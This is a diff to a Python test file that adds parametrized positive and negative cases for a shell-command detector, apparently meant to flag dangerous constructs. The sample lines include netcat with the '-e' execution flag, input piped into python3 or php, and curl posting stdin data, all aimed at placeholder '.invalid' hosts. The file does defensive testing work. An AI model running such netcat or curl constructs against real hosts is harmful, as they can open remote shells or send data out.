@@ -152,6 +152,9 @@ def test_composed_snippets_use_the_same_native_tree(checked_client: _CheckedClie
 
 @pytest.mark.parametrize(("name", "positive", "negative"), (
     ("netcat_exec_calls", "nc -e fixture.invalid peer.invalid 1234", "nc -s -e peer.invalid 1234"),
+    ("netcat_exec_calls", "printf x | nc -e sort fixture.invalid 1234",
+     "unused() { printf x | nc -e sort fixture.invalid 1234; }; :"),
+    ("netcat_exec_calls", "nc -e sort fixture.invalid 1234", "if false; then nc -e sort fixture.invalid 1234; fi"),
     ("stdin_interpreter_links", "cat input | python3", "cat input | python3 -m fixture"),
     ("stdin_interpreter_links", "cat input | php -d flag=0", "cat input | php -r 'true;'"),
     ("curl_binary_stdin_links", "cat input | curl --data-binary @- https://fixture.invalid",
